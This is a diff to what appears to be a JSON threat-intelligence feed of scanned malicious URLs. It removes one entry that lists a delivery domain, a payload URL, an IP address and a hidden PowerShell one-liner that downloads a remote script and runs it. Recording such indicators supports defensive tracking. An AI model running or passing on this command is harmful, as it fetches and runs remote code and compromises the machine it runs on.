@@ -5992,24 +5992,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmx3rzqcx07ye0omlhr73l324",
     "ScannedAt": "2026-11-30T21:24:02.295000+00:00"
-  },
-  {
-    "UrlDomain": "yuriycpa.com",
-    "DeliveryUrl": [
-      "workbrfr.com"
-    ],
-    "PayloadUrl": [
-      "https://workbrfr.com/d5fbf25b19abdb5e"
-    ],
-    "IP": [
-      "162.159.134.42"
-    ],
-    "Related": [],
-    "Payload": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d5fbf25b19abdb5e -useb).Content))\"; exit",
-    "ResolvedDownloadUrl": [
-      "https://workbrfr.com/d5fbf25b19abdb5e"
-    ],
-    "ReportId": "cmx3qiaoi05z70omlxoganb61",
-    "ScannedAt": "2026-11-30T20:42:29.221000+00:00"
   }
 ]
